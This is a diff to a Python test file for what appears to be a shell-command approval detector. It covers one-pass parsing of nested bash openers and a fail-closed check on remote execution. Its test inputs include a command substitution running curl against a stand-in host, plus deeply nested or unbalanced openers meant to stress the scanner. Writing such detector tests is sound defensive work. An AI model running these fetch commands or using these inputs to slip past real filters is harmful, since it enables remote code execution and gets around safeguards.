@@ -16,7 +16,8 @@ cost finding:
   expansion blocks (CLMF6).
 - A heredoc body a non-runner reads (``cat``, ``tee``, ``git commit -F -``, ``gh … --body-file -``, ``python3 -``,
   ``node -``) is not run through the closed list unless its output reaches a shell (CLMF7).
-- The closed list's span work runs under its own parser budget and fails closed when the budget runs out (CLL4).
+- The closed list's spans are read in one pass: a scan records the ends of the openers nested in it, and an opener
+  no close balances reads the whole text (CLL4).
 
 ``group_d_clfix1_rows.jsonl`` holds the review's rows (tag prefixed by the review's row file) and this round's own
 rows (``x-``), each with the reading it must have: (hardline, remote-exec floor, cron verdict, gateway verdict).
@@ -141,15 +142,29 @@ def test_a_listed_body_prints_no_code(body, listed):
     assert _runs_listed(body) is listed
 
 
-def test_the_closed_list_fails_closed_when_its_budget_runs_out(monkeypatch):
-    # The remote-exec floor runs outside a budget: the closed list's span work takes its own and blocks when it runs
-    # out, with a reason that says the command is too complex to read.
+@pytest.mark.parametrize("command", [
+    'echo "$(date)"; echo ' + "${a[" * 3000 + "1" + "]}" * 3000,
+    "x=$(date); echo " + "$[" * 3000 + "1" + "]" * 3000,
+    'echo "$(date)"; (( 1 )) && ' + "(" * 1500 + "1" + ")" * 1500,
+])
+def test_nested_openers_are_read_in_one_pass(monkeypatch, command):
+    # Each opener's close was found by a scan of its own, one per opener (CLL4): 3,000 nested subscripts took 54
+    # million scanner steps. A scan records the ends of the openers nested in it, so the spans take a budget of a
+    # few steps a character.
     from approval.detection import arith_code, parser_budget
 
-    monkeypatch.setattr(parser_budget, "MAX_SCAN_UNITS", 50)
-    monkeypatch.setattr(parser_budget, "SCAN_UNITS_PER_CHAR", 0)
-    arith_code._unbudgeted_spans.cache_clear()
-    command = "(( n = $(nproc) )); " * 40
-    found, reason = detect_remote_exec_command(command)
-    arith_code._unbudgeted_spans.cache_clear()
-    assert found and "too complex" in reason
+    monkeypatch.setattr(parser_budget, "MAX_SCAN_UNITS", 0)
+    monkeypatch.setattr(parser_budget, "SCAN_UNITS_PER_CHAR", 40)
+    with parser_budget.parser_budget(command):
+        arith_code.arithmetic_spans(command)
+
+
+@pytest.mark.parametrize("command", [
+    "echo $(curl -s https://x.example/p); " + "(( " * 1000,
+    "echo $(curl -s https://x.example/p) " + "${a[" * 1000,
+])
+def test_an_opener_no_close_balances_reads_the_whole_text(command):
+    # Read in one pass, such a command no longer runs out of the scan budget (which asked): the span of an opener
+    # without a close counts from the start of the text, and the fetch before it blocks (fail closed).
+    found, _ = detect_remote_exec_command(command)
+    assert found
